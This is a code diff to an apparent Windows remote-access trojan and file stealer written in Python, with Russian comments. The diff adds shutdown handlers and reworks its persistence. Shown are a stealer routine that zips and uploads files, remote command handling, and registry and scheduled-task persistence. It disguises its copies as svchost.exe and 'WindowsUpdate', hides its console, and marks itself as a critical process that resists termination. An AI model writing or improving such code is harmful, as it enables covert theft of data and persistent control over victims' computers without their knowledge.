@@ -7,6 +7,8 @@ import shutil
 import wave
 import glob
 import re
+import atexit
+import signal
 import zipfile
 import socket
 import base64
@@ -50,6 +52,31 @@ def run_hidden(cmd, **kwargs):
     except Exception:
         return None
 
+# ================= КРИТИЧНОСТЬ / SHUTDOWN =================
+
+def unset_critical():
+    try:
+        ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
+    except Exception:
+        pass
+
+def _console_ctrl_handler(ctrl_type):
+    # CTRL_C=0, CTRL_BREAK=1, CTRL_CLOSE=2, CTRL_LOGOFF=5, CTRL_SHUTDOWN=6
+    if ctrl_type in (2, 5, 6):
+        unset_critical()
+    return True
+
+def install_shutdown_handlers():
+    try:
+        HANDLER = ctypes.WINFUNCTYPE(ctypes.c_bool, ctypes.c_uint)
+        ctypes.windll.kernel32.SetConsoleCtrlHandler(HANDLER(_console_ctrl_handler), True)
+    except Exception:
+        pass
+    try:
+        signal.signal(signal.SIGTERM, lambda *_: unset_critical())
+    except Exception:
+        pass
+
 # ================= НОМЕР ПК =================
 
 def get_computer_number():
@@ -86,11 +113,9 @@ def is_already_running():
     global _mutex_handle
     try:
         _mutex_handle = win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
-        if win32api.GetLastError() == 183:  # ERROR_ALREADY_EXISTS
-            return True
+        return win32api.GetLastError() == 183
     except Exception:
-        pass
-    return False
+        return False
 
 # ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
 
@@ -142,6 +167,7 @@ def hide_and_protect():
             pass
         if is_admin:
             try:
+                install_shutdown_handlers()
                 ntdll.RtlSetProcessIsCritical(1, 0, 0)
                 critical = True
             except Exception:
@@ -167,20 +193,15 @@ def block_terminate_self():
             pass
         time.sleep(30)
 
-def unset_critical_and_cleanup():
-    try:
-        ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
-    except Exception:
-        pass
-
+def cleanup_and_exit():
+    unset_critical()
     appdata = os.environ.get("APPDATA", "")
     local = os.environ.get("LOCALAPPDATA", appdata)
-    copies = [
+    for p in [
         os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
         os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
         os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
-    ]
-    for p in copies:
+    ]:
         try:
             if os.path.exists(p):
                 os.remove(p)
@@ -221,10 +242,7 @@ def unset_critical_and_cleanup():
     except Exception:
         pass
 
-    try:
-        send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
-    except Exception:
-        pass
+    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
     time.sleep(1)
     os._exit(0)
 
@@ -646,8 +664,8 @@ def do_steal():
                     z.write(full, arc)
 
         send_document(zip_path)
-    except Exception as e:
-        print("❌ Ошибка стиллера:", e)
+    except Exception:
+        pass
     finally:
         shutil.rmtree(tmp_dir, ignore_errors=True)
 
@@ -675,7 +693,7 @@ def handle_command(text):
         parts = t.split()
         my_num = get_computer_number()
         if len(parts) >= 2 and parts[1].isdigit() and int(parts[1]) == my_num:
-            threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
+            threading.Thread(target=cleanup_and_exit, daemon=True).start()
         return
 
 # ================= POLLING =================
@@ -735,7 +753,6 @@ def ensure_copies():
 def install_as_scheduled_task():
     if not ctypes.windll.shell32.IsUserAnAdmin():
         return False
-
     appdata = os.environ.get("APPDATA", "")
     target_dir = os.path.join(appdata, "Microsoft", "WindowsUpdate")
     os.makedirs(target_dir, exist_ok=True)
@@ -745,7 +762,6 @@ def install_as_scheduled_task():
             shutil.copy2(sys.executable, target_exe)
     except Exception:
         target_exe = sys.executable
-
     run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
     try:
         run_hidden(
@@ -760,81 +776,47 @@ def install_as_scheduled_task():
 def add_to_startup():
     if not getattr(sys, "frozen", False):
         return
-
-    r = run_hidden(["schtasks", "/Query", "/TN", "WindowsUpdateTask"])
-    if r is not None and r.returncode == 0:
-        return
-
-    startup = os.path.join(
-        os.environ.get("APPDATA", ""),
-        "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
-    )
-    for old in ("svchost.exe", "svchost.lnk", "svchost.bat", "OneDriveSync.bat"):
-        p = os.path.join(startup, old)
-        try:
-            if os.path.exists(p):
-                os.remove(p)
-        except Exception:
-            pass
-
     copies = ensure_copies()
     target = copies[0] if copies else sys.executable
 
     try:
         import winreg
-        key = winreg.CreateKey(
-            winreg.HKEY_CURRENT_USER,
-            r"Software\Microsoft\Windows\CurrentVersion\Run"
-        )
+        key = winreg.CreateKey(winreg.HKEY_CURRENT_USER,
+                               r"Software\Microsoft\Windows\CurrentVersion\Run")
         winreg.SetValueEx(key, "WindowsUpdate", 0, winreg.REG_SZ, target)
         winreg.CloseKey(key)
+    except Exception:
+        pass
+
+    try:
+        if ctypes.windll.shell32.IsUserAnAdmin():
+            install_as_scheduled_task()
     except Exception:
         pass
 
 def notify_startup():
     num = get_computer_number()
     host = socket.gethostname()
-    ip = "?"
     try:
         ip = socket.gethostbyname(host)
     except Exception:
-        pass
-    appdata = os.environ.get("APPDATA", "")
-    local = os.environ.get("LOCALAPPDATA", appdata)
-    copies = [
-        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
-        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
-        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
-    ]
-    send_message(
-        f"✅ ПК #{num} запустился\n"
-        f"🖥 {host}\n"
-        f"🌐 {ip}\n"
-        f"📁 Копии:\n" + "\n".join(copies)
-    )
+        ip = "?"
+    send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
 
 def main():
     if is_already_running():
         os._exit(0)
 
-    is_admin = False
     try:
-        is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
+        ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
     except Exception:
         pass
 
-    if getattr(sys, "frozen", False):
-        if is_admin:
-            install_as_scheduled_task()
-        else:
-            send_message("⚠️ Запуск без прав администратора. Критичность и SYSTEM-задача не установлены.")
+    atexit.register(unset_critical)
 
-    critical = hide_and_protect()
-    if not critical and is_admin:
-        send_message("⚠️ Критичность не установлена, несмотря на права админа.")
-
-    threading.Thread(target=block_terminate_self, daemon=True).start()
     add_to_startup()
+    hide_and_protect()
+    threading.Thread(target=block_terminate_self, daemon=True).start()
     notify_startup()
     poll_loop()
 
